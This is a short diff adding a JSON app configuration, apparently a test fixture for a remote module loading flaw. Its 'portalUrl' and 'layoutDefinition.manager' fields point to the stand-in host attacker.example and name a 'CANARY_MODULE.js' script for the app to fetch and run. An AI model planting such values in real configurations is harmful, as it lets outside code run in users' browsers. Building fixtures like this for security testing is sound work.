@@ -1,0 +1,8 @@
+{
+  "wabVersion": "2.30",
+  "portalUrl": "https://attacker.example",
+  "map": {},
+  "widgetOnScreen": {},
+  "theme": {"name": "default", "sharedTheme": {}},
+  "layoutDefinition": {"manager": "https://attacker.example/CANARY_MODULE.js"}
+}
